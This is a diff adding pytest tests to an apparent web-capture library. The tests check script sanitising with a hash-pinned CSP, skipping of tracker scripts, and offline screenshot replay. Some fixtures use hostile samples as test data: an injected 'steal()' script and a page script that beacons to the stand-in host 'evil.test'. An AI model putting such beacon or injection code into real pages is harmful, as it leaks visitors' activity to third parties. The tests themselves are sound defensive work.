@@ -9,7 +9,7 @@ import pytest
 from geokit import captures
 from geokit.http import Http
 
-TYPES = {".css": "text/css", ".svg": "image/svg+xml", ".txt": "text/plain"}
+TYPES = {".css": "text/css", ".svg": "image/svg+xml", ".txt": "text/plain", ".js": "application/javascript"}
 
 
 def _site(pages):
@@ -195,3 +195,55 @@ def test_photo_slider_one_slide_wide():
                              "r => r.querySelector('.splide__slide').getBoundingClientRect().width)")
         b.close()
     assert widths[0] > 1000 and widths[1] < 500, widths
+
+
+
+def test_saved_pages_run_only_geokits_layout_script():
+    import base64
+    import hashlib
+    import re
+    out = captures.safe_html('<html><head></head><body><script>steal()</script><p>x</p></body></html>', "https://s.test/")
+    tags = re.findall(r"<script>(.*?)</script>", out, re.S)
+    assert len(tags) == 1 and "steal" not in out                    # only geokit's own script is left
+    h = "'sha256-" + base64.b64encode(hashlib.sha256(tags[0].encode()).digest()).decode() + "'"
+    assert h == captures.reveal_hash() and h in out                 # and the offline CSP pins it by hash
+    assert "<script>" not in captures.safe_html("<html><body></body></html>", "https://s.test/", reveal_script=False)
+
+
+def test_scripts_saved_trackers_skipped_assets_in_parallel(store):
+    pages = {
+        "/": '<html><head><script src="/app.js"></script>'
+             '<script src="https://www.googletagmanager.com/gtm.js?id=X"></script>'
+             + "".join(f'<link rel="stylesheet" href="/s{i}.css">' for i in range(8)) + "</head><body>hi</body></html>",
+        "/app.js": "document.body && 1;",
+        **{f"/s{i}.css": "p{}" for i in range(8)},
+    }
+    srv, url = _site(pages)
+    t = time.monotonic()
+    Http().get(url + "/")
+    assert store.asset(url + "/app.js")
+    assert not any("googletagmanager" in r["url"] for r in store._rows("SELECT url FROM captures"))
+    assert time.monotonic() - t < 5
+    srv.shutdown()
+
+
+@pytest.mark.skipif(not __import__("geokit.render", fromlist=["x"]).browser_available(), reason="needs Chrome")
+def test_screenshots_replay_the_pages_own_scripts(store, tmp_path):
+    pytest.importorskip("playwright.sync_api")
+    pages = {
+        # the script builds what a visitor sees (as carousels and canvas backgrounds do)
+        "/": '<html><head><title>Home</title><script src="/app.js"></script></head><body><h1>Welcome to the studio</h1>'
+             '<div id=fx></div></body></html>',
+        "/app.js": "addEventListener('DOMContentLoaded',()=>{document.getElementById('fx').textContent='drawn by script';"
+                   "document.body.dataset.ran='yes'});fetch('https://evil.test/beacon').catch(()=>0);",
+        "/plain": "<html><head><title>Plain</title><script src=/missing.js></script></head><body><p>No saved scripts here.</p></body></html>",
+    }
+    srv, url = _site(pages)
+    Http().get(url + "/")
+    Http().get(url + "/plain")
+    srv.shutdown()                                                  # rendered from the database alone
+    store.add(url="https://x", final_url="https://x", status=404, body="", source="asset")  # noise
+    r = captures.export(store, "127.0.0.1", tmp_path / "e", screenshots=True)
+    modes = json.loads((tmp_path / "e" / "screens" / "modes.json").read_text())
+    assert r["screenshots"] == 2
+    assert sorted(modes.values()) == ["scripts", "static"]          # replayed where scripts were saved
